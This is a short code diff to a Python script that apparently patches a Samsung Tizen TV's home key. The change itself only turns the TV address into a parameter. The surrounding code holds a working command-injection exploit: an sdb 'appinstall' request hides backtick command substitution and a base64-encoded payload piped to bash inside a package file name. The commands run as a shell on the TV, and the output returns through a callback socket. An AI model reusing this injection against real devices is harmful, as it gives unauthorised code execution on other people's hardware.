@@ -17,9 +17,9 @@ BACKUP = Path(__file__).resolve().parents[1] / "backup" / "home-key-original.txt
 TOOLS = Path(os.getenv("TIZEN_TOOLS", Path.home() / ".tizen-extension-platform/server/sdktools/data/tools"))
 
 
-def run_tv(command):
+def run_tv(command, tv=TV):
     with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as route:
-        route.connect((TV, 26101))
+        route.connect((tv, 26101))
         local = route.getsockname()[0]
     with socket.socket() as server:
         server.bind((local, 0))
@@ -29,10 +29,10 @@ def run_tv(command):
         encoded = base64.b64encode(payload.encode()).decode()
         request = "0 appinstall tpk probe.tpk`echo${IFS}" + encoded + "|base64${IFS}-d|bash`.tpk"
         # SDB returns "closed" even on success. Use the TV's callback for readback.
-        subprocess.run([TOOLS / "sdb", "-s", TV + ":26101", "shell", request],
+        subprocess.run([TOOLS / "sdb", "-s", tv + ":26101", "shell", request],
                        stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=12)
         with server.accept()[0] as client:
-            if client.getpeername()[0] != TV:
+            if client.getpeername()[0] != tv:
                 raise RuntimeError("Unexpected callback address")
             client.settimeout(5)
             return client.makefile().read()
